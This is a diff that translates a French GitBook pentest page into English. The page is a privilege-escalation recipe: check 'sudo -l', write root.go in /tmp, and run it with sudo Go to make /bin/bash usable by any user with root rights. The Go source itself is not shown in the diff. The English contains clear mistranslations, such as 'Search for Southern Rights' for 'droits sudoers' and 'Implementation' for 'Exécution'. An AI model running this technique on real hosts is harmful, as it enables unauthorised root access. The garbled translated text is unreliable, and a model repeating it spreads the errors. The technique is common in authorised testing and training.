@@ -2,21 +2,21 @@
 icon: terminal
 ---
 
-# Sudo (Go) - Élévation de privilèges Linux
+# Sudo (Go) - Linux Privilege Escalation
 
-**Recherche des droits sudoers :**
+**Search for Southern Rights:**
 
 ```bash
 sudo -l
 ```
 
-Possibilité d'exécuter Go en tant que root:
+Ability to run Go as root:
 
 <figure><img src="../../.gitbook/assets/image (1755).png" alt=""><figcaption></figcaption></figure>
 
-**Création du fichier root.go :**
+**Create root.go file:**
 
-* Déplacement vers le répertoire système `/tmp` et création d'un fichier `root.go` avec le code suivant en contenu :
+* Move to the system directory `/tmp` and create a `root.go` file with the following content code:
 
 ```go
 package main
@@ -37,9 +37,9 @@ func main() {
 }
 ```
 
-**Exécution du fichier root.go avec Go :**
+** Implementation of root.go file with Go:**
 
-* Utilisation de Go pour exécuter le fichier `root.go`, qui modifie les permissions de `/bin/bash` pour permettre à n'importe quel utilisateur de l'exécuter avec les privilèges de l'utilisateur root.
+* Using Go to run the `root.go` file, which changes the permissions of `/bin/bash` to allow any user to run it with root user privileges.
 
 ```bash
 sudo /usr/local/go/bin/go run root.go
